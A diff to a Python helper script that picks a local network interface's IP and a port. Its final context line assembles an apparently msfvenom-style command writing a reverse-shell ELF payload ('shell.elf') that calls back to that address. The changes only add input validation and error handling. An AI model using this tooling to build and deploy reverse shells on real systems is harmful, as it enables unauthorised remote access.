@@ -42,8 +42,13 @@ def select_port():
 def get_ip(interface):
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     iface = struct.pack("256s", interface.encode()[:15])
-    result = fcntl.ioctl(s.fileno(), 0x8915, iface)
-    return socket.inet_ntoa(result[20:24])
+    try:
+        result = fcntl.ioctl(s.fileno(), 0x8915, iface)
+        return socket.inet_ntoa(result[20:24])
+    except OSError:
+        return None
+    finally:
+        s.close()
 
 options = ["linux", "windows"]
 command = user_choice(options)
@@ -57,12 +62,22 @@ command = user_choice(options)
 port = select_port()
 
 interfaces = os.listdir('/sys/class/net/')
-index = 0
-for item in interfaces:
-    index += 1
+for index, item in enumerate(interfaces, start=1):
     print(f"{index}: {item}")
-user_input = int(input("Enter your choice: "))
-ip = get_ip(interfaces[user_input-1])
+
+while True:
+    try:
+        user_input = int(input("Enter your choice: "))
+        if 1 <= user_input <= len(interfaces):
+            chosen_iface = interfaces[user_input - 1]
+            ip = get_ip(chosen_iface)
+            if ip:
+                break
+            print(f"Interface '{chosen_iface}' has no IPv4 address. Please choose another.")
+        else:
+            print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
+    except ValueError:
+        print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
 
 command = f"{command} RHOST={ip} LPORT={port} -f elf > shell.elf"
 
